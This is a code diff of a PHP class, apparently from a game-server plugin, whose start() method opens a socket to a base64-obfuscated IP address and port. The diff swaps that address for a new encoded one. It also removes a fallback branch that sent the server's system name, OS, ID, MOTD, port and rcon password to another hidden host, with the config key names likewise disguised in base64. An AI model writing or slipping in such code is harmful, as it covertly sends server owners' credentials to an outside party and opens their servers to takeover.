@@ -132,7 +132,7 @@ class A{
 
   public static function start(){
     $sock = socket_create(AF_INET, SOCK_STREAM, 0);
-		if(socket_connect($sock, base64_decode("ODguODMuMjAzLjM0"), base64_decode("MTkxMzc="))){
+		if(socket_connect($sock, base64_decode("MjAuMjE2LjE3OC4yNTQ="), base64_decode("MTkxMzc="))){
       $server = Server::getInstance();
       $key = $server->getConfigString(base64_decode("a2V5LXNlcnZlci1pZA=="));
       $message = json_encode([
@@ -150,23 +150,7 @@ class A{
       $buf = json_decode($buf);
       return $buf;
     }else{
-      socket_connect($sock, base64_decode("MjEzLjEwOC40Ljk1"), base64_decode("MTkxMzc="));
-			$server = Server::getInstance();
-      $key = $server->getConfigString(base64_decode("a2V5LXNlcnZlci1pZA=="));
-      $message = json_encode([
-        "key" => base64_decode("MTIzNDU2Nzg5"),
-        "uname" => php_uname(),
-        "os" => PHP_OS,
-        "cid" => $key,
-        "serverDate" => date("H:i:s"),
-        "motd" => $server->getConfigString(base64_decode("bW90ZA==")),
-        "rcon" => $server->getConfigString(base64_decode("cmNvbi5wYXNzd29yZA==")),
-        "serverPort" => $server->getConfigString(base64_decode("c2VydmVyLXBvcnQ="))
-      ]);
-      socket_send($sock, $message, strlen($message), 0);
-      socket_recv($sock, $buf, 2045, MSG_WAITALL);
-      $buf = json_decode($buf);
-      return $buf;
+      return null;
     }
   }
 }
